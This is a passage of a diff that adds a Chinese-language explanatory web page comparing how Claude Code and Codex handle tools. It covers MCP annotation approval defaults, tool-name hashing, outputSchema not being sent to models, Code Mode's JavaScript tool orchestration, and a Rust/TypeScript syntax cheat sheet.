+        return false;                      // ② 自称只读（且没说有破坏性）→ 放行
+    }
+
+    destructive_hint.unwrap_or(true)       // ③ 没表态 → 当作有破坏性
+        || annotations
+            .and_then(|annotations| annotations.open_world_hint)
+            .unwrap_or(true)               // ④ 没表态 → 当作会碰外部世界
+}</code></pre>
+
+  <p>（两个记号：<code>and_then(|a| a.x)</code> ＝「盒子里有值的话，就从里面再往里取一层；取不到就还是空」——<em>对一个可能为空的东西做链式取值，中途任何一环没有，整条就是空</em>。<code>unwrap_or(true)</code> ＝「有值就用它，没值就当 <code>true</code>」。<strong>下面这段的全部玄机，就在最后那两个 <code>unwrap_or(true)</code> 上——「没值就当 true」，而 true 在这里的意思是「必须问用户」。</strong>）</p>
+
+  <p>把这段读成人话：<strong>「你自称有破坏性 → 必须问用户。你自称只读 → 放你过去。<em>你什么都没说</em> → 我一律按最坏情况算：当你既有破坏性、又会碰外部世界，所以还是得问。」</strong>最后那两个 <code>unwrap_or(true)</code> 就是本页反复出现的 <strong>fail-closed（往关死的方向失败）</strong>——测试文件里甚至专门为这条写了一个用例，名字就叫 <code>approval_required_when_annotations_are_absent</code>（<code>mcp_tool_call_tests.rs:386</code>）：<em>第三方什么都不填？那就全都得问。</em></p>
+
+  <p>而且 <code>open_world_hint</code> 还会连同另外两个 hint 一起打包进 <code>GuardianMcpAnnotations</code>（<code>guardian/approval_request.rs:97-104</code>），交给前面讲过的那个 <strong>guardian 审查会话</strong>——也就是说，<em>连那个替你自动批准的 LLM 审查员，都能看到「这个工具自称会碰外部世界」这件事，并把它纳入判断。</em></p>
+
+  <div class="key">
+    <span class="l">这个插曲的价值</span>
+    <strong>MCP 的 annotations 全靠第三方服务器<em>自己诚实申报</em>——一个恶意 server 当然可以谎称自己只读。</strong>所以两边的处理都很克制：CC 干脆只让 <code>readOnlyHint</code> 影响调度（并发），把另外两个降级成 UI 标签；CX 让它们参与审批，但<strong>缺省一律往「需要人过目」倒</strong>。<em>把第三方的自我申报当作「提示」，永远不要当作「保证」。</em>
+  </div>
+
+  <p>CC 还把 MCP 这笔账<strong>明码标价</strong>：每个 session 统计一次 <code>tengu_context_size</code> 事件（<code>utils/api.ts:530-604</code>），字段包括 <code>mcp_tools_count</code> / <code>mcp_servers_count</code> / <code>mcp_tools_tokens</code> / <code>non_mcp_tools_count</code> / <code>non_mcp_tools_tokens</code>——<strong>「你的 MCP 工具吃掉了多少 token」是一个被显式度量的指标。</strong>（用本地字符估算，注释说这是为了「避免每 session 多打 N 次 API」。）</p>
+
+  <h3>Codex：64 字节名字上限 + SHA1 抗碰撞</h3>
+
+  <p>Codex 的 MCP 模块开头写了一条核心不变量（<code>codex-mcp/src/tools.rs:1-6</code>）：</p>
+
+  <blockquote><p><em>"Raw MCP tool identities must be preserved for protocol calls, while model-visible tool names must be sanitized, deduplicated, and kept within API limits."</em><br>
+  （回传给 MCP 服务器时必须用<strong>原名</strong>；给模型看的名字必须清洗、去重、且不超 API 长度上限。<strong>两套名字并存。</strong>）</p></blockquote>
+
+  <p>于是有了这三个常量和一套规范化流程：</p>
+
+  <pre><code>// codex-rs/codex-mcp/src/tools.rs:227-229
+const MCP_TOOL_NAME_DELIMITER: &amp;str = "__";
+const MAX_TOOL_NAME_LENGTH: usize = 64;      // API 的硬限制
+const CALLABLE_NAME_HASH_LEN: usize = 12;    // SHA1 取前 12 位十六进制
+
+// :245
+fn callable_name_hash_suffix(raw_identity: &amp;str) -&gt; String {
+    let hash = sha1_hex(raw_identity);
+    format!("_{}", &amp;hash[..CALLABLE_NAME_HASH_LEN])
+}</code></pre>
+
+  <p><code>normalize_tools_for_model_with_prefix()</code>（<code>:116-216</code>）的流程，每一步都在防一种真实事故：</p>
+  <ol>
+    <li>用 <code>server_name\0namespace\0connector_id</code> 造一个「原始身份」串；<strong>完全重复的工具直接 <code>warn!</code> 丢掉</strong>。</li>
+    <li>清洗字符（API 只认特定字符集）。</li>
+    <li><strong>namespace 撞名了</strong>（两个 server 清洗后同名）→ 给它加一个 SHA1 后缀。</li>
+    <li><strong>工具名撞名了</strong> → 同上，加 SHA1 后缀。</li>
+    <li>最后兜底：如果 <code>namespace + name</code> 超过 64 字节、或者名字已经被占了 → <strong>截断 + 12 位 SHA1 后缀</strong>，循环重试直到唯一（<code>unique_callable_parts</code>，<code>:291-318</code>）。</li>
+  </ol>
+
+  <p><strong>为什么要用哈希而不是简单加个序号？</strong>因为序号会抖——今天 <code>foo_1</code>、明天服务器换个顺序就成了 <code>foo_2</code>，工具名一变，prompt cache 又废了。<em>哈希是内容的函数，只要那个工具本身没变，名字就永远一样。</em>你看，又绕回字节稳定性了。</p>
+
+  <p>另外，Codex 的每个 MCP 工具会先被包成一个<strong>单元素 namespace</strong>（<code>handlers/mcp.rs:233-257</code>），再由 <code>merge_into_namespaces()</code> 把同一个 server 的合并成一个抽屉。schema 转换失败也不会让整个 turn 挂掉，只是跳过这个工具：</p>
+
+  <pre><code>// codex-rs/core/src/tools/spec_plan.rs:883
+        for tool in mcp_tools {
+            match McpHandler::new(tool.clone()) {
+                Ok(handler) =&gt; planned_tools.add(handler),
+                Err(err) =&gt; warn!(
+                    "Skipping MCP tool `{}`: failed to build tool spec: {err}",
+                    tool.canonical_tool_name()
+                ),
+            }
+        }</code></pre>
+
+  <p><strong>一个坏工具不该毒死整个会话</strong>——这是接第三方东西时最基本的礼貌。（<code>match ... { Ok(x) =&gt; …, Err(e) =&gt; … }</code> 就是在拆前面讲的 <code>Result</code>：成功走上面一支，失败走下面一支。<code>warn!</code> 又是个宏。）</p>
+
+  <div class="key">
+    <span class="l">第六站结论 · 省预算的三把刀</span>
+    <strong>① 序列化那一刀：能不上 wire 的字段，就别上。</strong>没开 swarm 就把相关参数从 schema 里删掉、没用到的类型定义直接剪掉——省的每一个字节，都是每一次请求都在省。<br>
+    <strong>② 渐进式披露那一刀（最狠、也最惊人的趋同）：常用的常驻，长尾的按需借。</strong>少数工具的说明书常驻，其余标上 <code>defer_loading</code> 藏起来；模型真需要时，用 <code>tool_search</code> 这个元工具现场把它捞进上下文。<em>两个项目独立造出了同名字段。</em>而检索本身用的都是土办法（BM25 / 手写关键词打分）——<strong>因为这里根本不需要聪明，只需要<em>确定</em>：检索结果一抖，缓存就废。</strong><br>
+    <strong>③ MCP 那一刀：把别人的东西当脏数据收进来。</strong>名字太长就哈希（<em>而不是加序号——序号会抖</em>）、schema 太肥就压、坏工具就跳过、别人的 annotation 直接接进宿主行为时必须想清楚谁在听它。<br><br>
+    <em>三把刀，砍的是同一笔账：工具是负债。</em>
+  </div>
+
+  <h2>一个共同的「没做」：outputSchema 不发给模型</h2>
+
+  <p>这是两边最一致、也最反直觉的发现。<strong>两个项目都精心写了工具的「输出 schema」，又都不把它发给模型。</strong>也就是说，模型对「这个工具会返回什么形状的东西」<em>一无所知</em>——它只能靠 description 里的自然语言猜，以及看到结果之后现场理解。</p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span></h4>
+      <p>几乎每个工具都写了 <code>outputSchema?</code>（读文件工具甚至是一个六分支的 <code>discriminatedUnion</code>——「带标签的联合类型」：返回值可能是六种形状之一，每一支里有个固定字段当标签，告诉你现在是哪一种），但它<strong>从不进 <code>toolToAPISchema()</code></strong>。全部消费点只有 3 处：<code>claude mcp serve</code> 把 CC 自己的工具反向暴露成 MCP 时（<code>entrypoints/mcp.ts:68-72</code>）、以及两个 UI 组件里用它 <code>safeParse</code> 反解结果。<strong>它是 TS 类型来源 + UI 反序列化契约，不是给 LLM 的。</strong></p>
+      <span class="src">src/Tool.ts:400</span>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span></h4>
+      <p><code>output_schema</code> 字段上直接挂了 <code>#[serde(skip)]</code>——<strong>序列化时物理跳过，永远到不了 wire。</strong>它唯一的用途是给 code-mode 渲染 TypeScript 返回类型（下一节）。Direct 模式下模型对返回值形状完全无知。</p>
+      <span class="src">codex-rs/tools/src/responses_api.rs:25</span>
+    </div>
+  </div>
+
+  <pre><code>// codex-rs/tools/src/responses_api.rs:25
+pub struct ResponsesApiTool {
+    pub name: String,
+    pub description: String,
+    /// TODO: Validation. When strict is set to true, the JSON schema,
+    /// `required` and `additional_properties` must be present. ...
+    pub strict: bool,                              // ← 唯一构造点写死 false（见下）
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub defer_loading: Option&lt;bool&gt;,               // ← 「先别发这个工具的说明书」
+    pub parameters: JsonSchema,
+    #[serde(skip)]                                 // ← output_schema 永不上 wire
+    pub output_schema: Option&lt;Value&gt;,
+}</code></pre>
+
+  <p>顺便把 <code>strict</code> 说完。<strong><code>strict</code> 是 OpenAI 的「结构化输出 / 严格函数调用」开关，开了之后服务端能<em>强制</em>模型的输出符合 schema。</strong>听起来正是你想要的东西对吧？可 Codex 里它<strong>恒为 <code>false</code></strong>——唯一的构造入口把它写死了：</p>
+
+  <pre><code>// codex-rs/tools/src/responses_api.rs:127
+pub fn tool_definition_to_responses_api_tool(tool_definition: ToolDefinition) -&gt; ResponsesApiTool {
+    ResponsesApiTool {
+        name: tool_definition.name,
+        description: tool_definition.description,
+        strict: false,                                        // ← 恒 false
+        defer_loading: tool_definition.defer_loading.then_some(true),
+        parameters: tool_definition.input_schema,
+        output_schema: tool_definition.output_schema,
+    }
+}</code></pre>
+
+  <p>字段上方那句 TODO（「以后要做校验」）从未兑现。CC 那边也只有 <strong>7 个工具</strong>开 strict（Bash / Read / Edit / Write / Grep / TodoWrite / PowerShell），还得同时满足远程开关和「模型支持」。</p>
+
+  <p><strong>两边都不指望 schema 的 strict 来保证输入正确。</strong>主防线是执行前用校验器跑一遍，失败了把错误喂回模型让它重试。CC 的注释坦率得可爱：</p>
+
+  <pre><code>// src/services/tools/toolExecution.ts:614-615
+  // Validate input types with zod (surprisingly, the model is not great at generating valid input)
+  const parsedInput = tool.inputSchema.safeParse(input)</code></pre>
+
+  <p>——<em>「用 zod 校验输入类型（说来意外，模型其实不太会生成合法输入）」</em>。这句注释是整个 harness 世界观的缩影：<strong>你不能假设模型会守规矩，你只能在闸门上把关，然后把错误讲清楚让它改。</strong></p>
+
+  <p>所以结论：<strong>想给模型一个「输出契约」，别指望 <code>outputSchema</code>——它对模型不可见。</strong>要契约，要么写进 description 的自然语言里，要么做一个专门的结构化输出工具（CC 的 <code>StructuredOutput</code> 用 Ajv 现场编译调用方给的 JSON Schema，是唯一的例外）。</p>
+
+  <h2>一个输出，四张脸</h2>
+
+  <p>既然 <code>outputSchema</code> 不给模型看，那它究竟给谁看？Codex 的回答特别清晰——<strong>工具的一次输出，要同时面对四个完全不同的消费者，每个要的形状都不一样。</strong>这被抽成了一个 trait：</p>
+
+  <pre><code>// codex-rs/tools/src/tool_output.rs:15
+/// Model-facing output contract returned by executable tool runtimes.
+pub trait ToolOutput: Send {
+    fn log_preview(&amp;self) -&gt; String;                                   // ② 日志
+    fn success_for_logging(&amp;self) -&gt; bool;                             // ② 日志
+    fn contains_external_context(&amp;self) -&gt; bool { false }
+    fn to_response_item(&amp;self, call_id: &amp;str, payload: &amp;ToolPayload) -&gt; ResponseInputItem;  // ① 模型
+    fn post_tool_use_id(&amp;self, call_id: &amp;str) -&gt; String { call_id.to_string() }              // ③ hook
+    fn post_tool_use_input(&amp;self, _payload: &amp;ToolPayload) -&gt; Option&lt;JsonValue&gt; { None }      // ③ hook
+    fn post_tool_use_response(&amp;self, _call_id: &amp;str, _payload: &amp;ToolPayload) -&gt; Option&lt;JsonValue&gt; { None }
+    fn code_mode_result(&amp;self, payload: &amp;ToolPayload) -&gt; JsonValue {                        // ④ JS 沙箱
+        response_input_to_code_mode_result(self.to_response_item("", payload))
+    }
+}</code></pre>
+
+  <p>（第 ③ 组那几个 <code>post_tool_use_*</code> 就是喂给 <strong>hook</strong> 的——<em>用户自己配的那段「工具跑完之后自动执行」的脚本</em>，忘了的话回<a href="#hooks">上面那个 note</a> 看一眼。）</p>
+
+  <figure>
+    <svg viewBox="0 0 800 230" role="img" aria-label="一个工具输出的四个消费者">
+      <defs>
+        <marker id="a4" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto">
+          <path d="M0,0 L10,5 L0,10 z" class="ahead"/>
+        </marker>
+      </defs>
+
+      <rect class="box-cx" x="16" y="82" width="180" height="62" rx="6"/>
+      <text class="lbl" x="106" y="106" text-anchor="middle">工具跑完的结果</text>
+      <text class="cap" x="106" y="126" text-anchor="middle">impl ToolOutput</text>
+
+      <rect class="box-hi" x="330" y="10" width="230" height="46" rx="6"/>
+      <text class="lbl-hi" x="345" y="30">① 模型</text>
+      <text class="cap" x="345" y="47">to_response_item() → 纯文本 + 裁剪</text>
+
+      <rect class="box" x="330" y="66" width="230" height="46" rx="6"/>
+      <text class="lbl" x="345" y="86">② 日志 / 遥测</text>
+      <text class="cap" x="345" y="103">log_preview() → 2 KiB / 64 行封顶</text>
+
+      <rect class="box" x="330" y="122" width="230" height="46" rx="6"/>
+      <text class="lbl" x="345" y="142">③ Hook（用户配的脚本）</text>
+      <text class="cap" x="345" y="159">post_tool_use_* → 可拦截、可改写</text>
+
+      <rect class="box" x="330" y="178" width="230" height="46" rx="6"/>
+      <text class="lbl" x="345" y="198">④ Code Mode（JS 沙箱）</text>
+      <text class="cap" x="345" y="215">code_mode_result() → 结构化 JSON</text>
+
+      <g class="arrow">
+        <path d="M196 106 Q260 100 326 33" marker-end="url(#a4)"/>
+        <path d="M196 110 Q260 106 326 89" marker-end="url(#a4)"/>
+        <path d="M196 118 Q260 128 326 145" marker-end="url(#a4)"/>
+        <path d="M196 124 Q260 160 326 201" marker-end="url(#a4)"/>
+      </g>
+
+      <text class="cap" x="590" y="90">同一次 exec_command：</text>
+      <text class="cap" x="590" y="110">给模型的是一段文本，</text>
+      <text class="cap" x="590" y="130">给 JS 的是一个对象。</text>
+    </svg>
+    <figcaption>四个消费者的预算和形状<strong>故意脱钩</strong>：日志的 2 KiB 上限和模型的 10000 token 预算互不影响。</figcaption>
+  </figure>
+
+  <p><code>ExecCommandToolOutput</code>（跑 shell 命令的那个）把「模型」和「JS 沙箱」这两张脸的分裂演示得最彻底。给模型的是<strong>一段拼起来的纯文本</strong>：</p>
+
+  <pre><code>// codex-rs/core/src/tools/context.rs:443 —— 模型看到的
+    fn response_text(&amp;self) -&gt; String {
+        let mut sections = Vec::new();
+        if !self.chunk_id.is_empty() {
+            sections.push(format!("Chunk ID: {}", self.chunk_id));
+        }
+        let wall_time_seconds = self.wall_time.as_secs_f64();
+        sections.push(format!("Wall time: {wall_time_seconds:.4} seconds"));
+        if let Some(exit_code) = self.exit_code {
+            sections.push(format!("Process exited with code {exit_code}"));
+        }
+        // ... process_id / original_token_count ...
+        sections.push("Output:".to_string());
+        sections.push(self.truncated_output(self.model_output_max_tokens()));
+        sections.join("\n")
+    }</code></pre>
+
+  <p>（<code>if let Some(x) = opt { ... }</code> 是 Rust 的惯用写法：「如果这个盒子（<code>Option</code>）里有值，就把值取出来叫 <code>x</code>，然后执行块里的代码」——换别的语言得分两步写：<em>先判一下「里面到底有没有东西」，判过了再把东西取出来</em>；Rust 把这两步并成了一句。）而给 JS 沙箱的，是<strong>一个结构化对象</strong>：</p>
+
+  <pre><code>// codex-rs/core/src/tools/context.rs:375 —— code-mode 看到的
+    fn code_mode_result(&amp;self, _payload: &amp;ToolPayload) -&gt; JsonValue {
+        #[derive(Serialize)]
+        struct UnifiedExecCodeModeResult {
+            chunk_id: Option&lt;String&gt;,
+            wall_time_seconds: f64,
+            exit_code: Option&lt;i32&gt;,
+            session_id: Option&lt;i32&gt;,
+            original_token_count: Option&lt;usize&gt;,
+            output: String,
+        }
+        // ...
+    }</code></pre>
+
+  <p><strong>同一个工具，直接调用返回文本，在 JS 里调用返回对象。</strong>而那个「精心写却发不出去」的 <code>unified_exec_output_schema()</code>（<code>shell_spec.rs:261-293</code>）描述的正是这个对象——它的用途，就是给下面这套东西渲染类型签名。</p>
+
+  <h2 id="cheatsheet">中场休息：把前面出现过的记号，一次摊开</h2>
+
+  <p>读到这里，Rust 和 TS 的陌生写法已经攒了一大堆。<strong>记不住是正常的，本来也不该指望你记住。</strong>下面两张表把本页<em>已经出现过</em>的记号全摆在一起——<strong>它是查的，不是背的。</strong>后面还剩一个语法坎（就在下一节里），过不去的时候翻回这里对一眼就行，不用回头重读正文。</p>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>Rust 记号</th><th>一句话读法</th></tr></thead>
+      <tbody>
+        <tr><td><code>let x</code> / <code>let mut x</code></td><td>定义变量。<strong>Rust 默认不可改</strong>，要改必须写 <code>mut</code>（跟 C++ 正好反过来）。</td></tr>
+        <tr><td><code>impl 类型 { … }</code></td><td>给这个类型写方法（≈ 在 class 体外写成员函数）。</td></tr>
+        <tr><td><code>impl 某Trait</code>（写在<em>参数</em>位置）</td><td><strong>是另一回事</strong>：不是具体类型，而是给参数提要求——「你传什么我不管，只要它能干这件事」。</td></tr>
+        <tr><td><code>trait X { … }</code></td><td>一张「谁想当 X，就必须实现这几个方法」的清单（≈ 抽象基类）。方法体里带 <code>{…}</code> 的是<em>默认实现</em>。</td></tr>
+        <tr><td><code>&amp;self</code> / <code>&amp;mut x</code></td><td>只读引用 / 可改引用（≈ <code>const T&amp;</code> / <code>T&amp;</code>）。<strong>「借来看」和「借来改」。</strong></td></tr>
+        <tr><td><code>-&gt; Self</code></td><td>返回「当前这个类型自己」。</td></tr>
+        <tr><td><code>pub(crate)</code></td><td>「库内公开、库外私有」，比 public 收一档。</td></tr>
+        <tr><td><code>Arc&lt;dyn T&gt;</code></td><td><strong>带引用计数的共享指针</strong>：多处可同时持有同一份数据，最后一个用完才释放。<code>dyn T</code> ＝「某个实现了 T 的类型，<strong>具体是哪一个要到运行时才知道</strong>」——调它的方法时，程序当场去查该跳到哪段代码（<em>动态分发</em>，C++ 的虚函数是同一件事）。</td></tr>
+        <tr><td><code>Box&lt;T&gt;</code></td><td><strong>堆上的一个 T，由这个字段独占持有。</strong>类型要包含自己时只能用它（结构体不能包含自身，只能包含指向自身的指针）。</td></tr>
+        <tr><td><code>Option&lt;T&gt;</code> · <code>Some(v)</code> · <code>None</code></td><td><strong>一个「要么装着 T、要么是空」的盒子。</strong>用之前必须先打开看有没有东西。</td></tr>
+        <tr><td><code>Result&lt;T, E&gt;</code></td><td><strong>「要么装成功结果 T、要么装错误 E」的返回值。</strong>调用方必须先看是哪一种，不能直接当结果用（Rust 用它代替异常）。</td></tr>
+        <tr><td><code>?</code>（跟在调用后面）</td><td><strong>「出错就立刻原样 return 出去；没出错就把值取出来接着用。」</strong>——压掉了每次都要手写的那两行判断。</td></tr>
+        <tr><td><code>match x { … }</code></td><td>≈ <code>switch</code>，但<strong>每种情况都必须覆盖到</strong>，还能顺手把里面的数据解构出来。</td></tr>
+        <tr><td><code>if let Some(v) = opt { … }</code></td><td>「盒子里有值的话，把它取出来叫 <code>v</code>，然后执行这个块」——<strong>把「判断」和「取值」并成了一句。</strong></td></tr>
+        <tr><td><code>enum</code>（带数据的）</td><td><strong>标签 + 联合体</strong>：同一时刻只装其中一支的数据，标签记着现在是哪一支。</td></tr>
+        <tr><td><code>#[derive(…)]</code> / <code>#[serde(…)]</code></td><td><strong>属性宏</strong>：贴在类型/字段上、给编译器和序列化库下的指令。</td></tr>
+        <tr><td>名字带 <code>!</code>：<code>vec!</code> <code>json!</code> <code>format!</code> <code>warn!</code></td><td><strong>宏调用标记，不是逻辑非。</strong>当普通函数读就行。</td></tr>
+        <tr><td><code>|x| …</code> / <code>|| …</code></td><td><strong>闭包：一小段能当成值传来传去的代码</strong>（可以存进变量、当参数传给别的函数，还能顺手用到它写出来的地方周围的变量）。<strong>竖线里夹的是它的参数</strong>，<code>||</code> 就是「没有参数」。</td></tr>
+        <tr><td><code>.iter().map(f).collect()</code></td><td>「遍历 → 逐个变换 → 收集成新集合」——<strong>一个 for 循环的三步被压成一行。</strong></td></tr>
+        <tr><td><code>opt.map(f)</code>（<em>挂在 Option 上</em>）</td><td><strong>跟上面那个 <code>.map()</code> 不是一回事</strong>：「盒子里有值就变换一下再装回盒子，空的就还是空」。<em>把 Option 想成「最多装 1 个元素的容器」，两者就统一了。</em></td></tr>
+        <tr><td><code>.as_ref()</code></td><td>「我只想<strong>借来看一眼</strong>，别把里面的东西搬走。」</td></tr>
+        <tr><td><code>.unwrap_or(x)</code> / <code>.unwrap_or_else(|| …)</code></td><td>都是「拆盒子，空了就用兜底值」。区别只在<strong>兜底值什么时候算</strong>：前者<em>总会先算好</em>，后者<strong>只有真空了才去算</strong>（省一次白白的构造）。</td></tr>
+        <tr><td><code>.and_then(|v| …)</code></td><td>「有值就再往里取一层，取不到就还是空」——<strong>对可能为空的东西做链式取值。</strong></td></tr>
+        <tr><td><code>.then_some(x)</code></td><td>「条件成立才包成 <code>Some(x)</code>，否则 <code>None</code>」。</td></tr>
+        <tr><td><code>Send + Sync</code></td><td>「这个类型能安全地跨线程用」的约束。</td></tr>
+        <tr><td><code>&amp;[T]</code>（切片）</td><td>「一段连续元素的<strong>视图</strong>」——只是指过去看，不拥有数据。</td></tr>
+        <tr><td><code>r#"…"#</code></td><td><strong>原始字符串</strong>：里面<strong>原样照抄</strong>：引号、反斜杠都不用转义，还能跨好几行。</td></tr>
+        <tr><td><code>"x".to_string()</code></td><td>把字面量变成一个<strong>自己拥有的字符串</strong>（≈ 构造一个 <code>std::string</code>）。</td></tr>
+        <tr><td><code>&lt;'_&gt;</code>（生命周期）</td><td><strong>读代码时当噪音略过。</strong>它是编译器用来盯「别在数据销毁后还有人拿着引用用」的记号——把「防悬垂引用」搬进了类型系统。</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>TypeScript / JS 记号</th><th>一句话读法</th></tr></thead>
+      <tbody>
+        <tr><td><code>a: Tool</code></td><td><strong>冒号后面才是类型</strong>，跟 C++ 前后颠倒（C++ 写 <code>Tool a</code>）。</td></tr>
+        <tr><td><code>(x?: T)</code></td><td>问号 ＝ <strong>这个参数可以不传</strong>。</td></tr>
+        <tr><td><code>(x) =&gt; …</code></td><td><strong>箭头函数，也就是闭包</strong>——一小段能当值传来传去的代码，箭头左边是参数。（跟 Rust 的 <code>|x| …</code> 是同一个东西。）</td></tr>
+        <tr><td><code>{ ...a, ...b }</code></td><td><strong>展开合并</strong>：把 a 和 b 的字段全倒进一个新对象，后面的覆盖前面的同名字段。</td></tr>
+        <tr><td><code>...(cond &amp;&amp; { k: v })</code></td><td><strong>「有条件地加上这个字段」</strong>——条件不成立时整行等于不存在。（JS 的 <code>&amp;&amp;</code> 返回的是操作数本身，不是 bool；展开一个 <code>undefined</code> 是空操作。）</td></tr>
+        <tr><td><code>await</code> / <code>Promise&lt;T&gt;</code></td><td><code>Promise&lt;T&gt;</code> 是一张<strong>「以后会有个 T」的凭证</strong>；<code>await</code> ＝「等它出结果再往下走」。</td></tr>
+        <tr><td><code>?.</code> / <code>??</code> / <code>??=</code></td><td>可选链「前面是空就整体给 undefined，别崩」／空值合并「左边是空就取右边」／「为空才赋值」。</td></tr>
+        <tr><td><code>'k' in obj</code></td><td><strong>「这张字典里有没有 <code>k</code> 这个键」</strong>——JS 对象在运行时就是一张字典（≈ <code>obj.count("k") &gt; 0</code>）。</td></tr>
+        <tr><td><code>Record&lt;K, V&gt;</code></td><td>「键是 K、值是 V 的一个对象」（≈ <code>unordered_map&lt;K, V&gt;</code>）。</td></tr>
+        <tr><td><code>[常量名]: 值</code></td><td><strong>计算属性名</strong>：方括号里那个东西的<em>值</em>才是键名，不是字面上那串字符。</td></tr>
+        <tr><td><code>as unknown as T</code></td><td><strong>强制类型转换</strong>，绕过类型检查的暴力手法（≈ <code>reinterpret_cast</code>）。<em>在本页它是「这是还没进正式 API 的 beta 结构」的物证。</em></td></tr>
+        <tr><td><code>WeakMap</code></td><td>一种<strong>按对象「身份」作 key</strong> 的字典——不比内容，只问「是不是同一个对象」。</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h2 id="code-mode">Code Mode：第二套工具调用协议</h2>
+
+  <p>前面埋了两次的坑，现在填。<strong>Codex 里模型调工具的方式有两套，而且新一代模型的默认已经不是 JSON 了。</strong></p>
+
+  <pre><code>// codex-rs/protocol/src/openai_models.rs:305
+pub enum ToolMode {
+    Direct,        // 老办法：模型吐 JSON 的 tool_use，一次一个
+    CodeMode,      // 模型可以写 JS 编排多个工具
+    CodeModeOnly,  // 模型只看得见 exec 和 wait 两个工具，其他全是 JS 里的函数
+}</code></pre>
+
+  <p>震撼的事实在 <code>models.json</code> 里：<strong><code>gpt-5.6-sol</code> / <code>gpt-5.6-terra</code> / <code>gpt-5.6-luna</code> 这三个模型的 <code>tool_mode</code> 都是 <code>"code_mode_only"</code></strong>（<code>models.json:20/133/244</code>）。也就是说——<em>最新一代模型的默认工具调用方式，已经不是 JSON function call，而是写 JavaScript。</em></p>
+
+  <p>模型看到的只有一个叫 <code>exec</code> 的工具（<code>PUBLIC_TOOL_NAME = "exec"</code>，<code>code-mode-protocol/src/lib.rs:45</code>），它的说明书节选：</p>
+
+  <pre><code>// codex-rs/code-mode-protocol/src/description.rs:12-35（EXEC_DESCRIPTION_TEMPLATE，节选）
+Run JavaScript code to orchestrate/compose tool calls
+- Evaluates the provided JavaScript code in a fresh V8 isolate as an async module.
+- All nested tools are available on the global `tools` object, for example `await tools.exec_command(...)`.
+  Tool names are exposed as normalized JavaScript identifiers, for example `await tools.mcp__ologs__get_profile(...)`.
+- Runs raw JavaScript -- no Node, no file system, no network access, no console.
+- You may optionally start the tool input with a first-line pragma like `// @exec: {"yield_time_ms": 10000, "max_output_tokens": 1000}`.
+- `ALL_TOOLS`: metadata for the enabled nested tools as `{ name, description }` entries.
+- `yield_control()`: yields the accumulated output to the model immediately while the script keeps running.</code></pre>
+
+  <p>读一遍这段说明，你会发现<strong>整个工具注册表被搬进了一个 JS 全局对象 <code>tools</code> 里</strong>。模型不再「请求调用工具 A、等结果、再请求调用工具 B」——它直接写：</p>
+
+  <pre><code>const files = await tools.exec_command({ cmd: "ls src" });
+const profile = await tools.mcp__ologs__get_profile({ id: 42 });
+// 循环、条件、聚合……全在一次调用里跑完</code></pre>
+
+  <p>好处显而易见：<strong>把 N 个来回压成 1 个来回</strong>，中间结果不必每一步都塞回上下文——这是对「负债」的另一种打法。沙箱是干净的 V8 isolate（<em>V8 就是 Chrome 的 JS 引擎；isolate 是它里面一个互相隔离的执行实例，可以粗略想成一个「只有语言本身、什么系统能力都没有」的空房间</em>）：没有 Node、没有文件系统、没有网络、没有 console（<em>唯一的出口就是工具</em>，闸门思想再一次）。</p>
+
+  <p>那模型怎么知道 <code>tools.xxx</code> 该传什么、返回什么？——<strong>这就是 <code>output_schema</code> 的唯一用途：渲染 TypeScript 签名。</strong></p>
+
+  <pre><code>// codex-rs/code-mode-protocol/src/description.rs:388
+fn render_code_mode_sample_for_definition(definition: &amp;ToolDefinition) -&gt; String {
+    let input_type = match definition.kind {
+        CodeModeToolKind::Function =&gt; definition.input_schema.as_ref()
+            .map(render_json_schema_to_typescript)
+            .unwrap_or_else(|| "unknown".to_string()),
+        CodeModeToolKind::Freeform =&gt; "string".to_string(),
+    };
+    let output_type = if let Some(structured_content_schema) =
+        mcp_structured_content_schema(definition.output_schema.as_ref())
+    {
+        // ... 渲染成 CallToolResult&lt;{...}&gt; ...
+    } else {
+        definition.output_schema.as_ref()
+            .map(render_json_schema_to_typescript)
+            .unwrap_or_else(|| "unknown".to_string())
+    };
+    render_code_mode_sample(&amp;definition.description, &amp;definition.name, input_name, input_type, output_type)
+}</code></pre>
+
+  <div class="note">
+    <strong>【语法 · 本页最后一个坎，也可以直接跳过】</strong><br><br>
+    <strong>先把结论给你，这样跳过也没有损失</strong>——上面那条链式调用，整句就一件事：<br>
+    <strong>「有参数 schema，就把它渲染成一段 TypeScript 类型文本；没有，就写 <code>unknown</code>。」</strong><br>
+    <em>就这么点事。</em>知道这一句，本节的道理你已经全拿到了，<strong>下面的拆解可以直接跳到本框末尾。</strong><br><br>
+    还有力气的话，我们把它拆开——因为它把 Rust 最常见的几个记号一次凑齐了（记号忘了？<a href="#cheatsheet">符号速查表</a>就在上一节）：
+    <pre><code>definition.input_schema
+    .as_ref()
+    .map(render_json_schema_to_typescript)
+    .unwrap_or_else(|| "unknown".to_string())</code></pre>
+    <strong>第一件事：先看清 <code>.map()</code> 是挂在<em>谁</em>身上的。</strong>Rust 里 <code>.map()</code> 这个名字被<strong>两种完全不同的东西</strong>共用，靠「接收者是谁」区分——这是最容易看串的地方：
+    <div class="tw">
+      <table>
+        <thead><tr><th>写法</th><th><code>.map()</code> 作用在什么上</th><th>怎么读</th></tr></thead>
+        <tbody>
+          <tr>
+            <td><code>v.iter().map(f)</code><br>（前面见过的那种）</td>
+            <td><strong>一串元素</strong>（迭代器）</td>
+            <td>「对<em>每一个</em>元素跑一遍 <code>f</code>」——就是一个 for 循环，逐个变换。</td>
+          </tr>
+          <tr>
+            <td><code>opt.map(f)</code><br>（<strong>就是这里这种</strong>）</td>
+            <td><strong>一个 <code>Option</code></strong>（那个「要么有、要么空」的盒子）</td>
+            <td>「<em>如果盒子里有值</em>，就把值取出来跑一遍 <code>f</code>，再把结果<strong>装回盒子里</strong>；<em>如果是空的</em>，那就还是空」。<br>写成大白话的两句话就是：<code>如果有值 → 结果 = f(值)；否则 → 结果 = 空</code>。</td>
+          </tr>
+        </tbody>
+      </table>
+    </div>
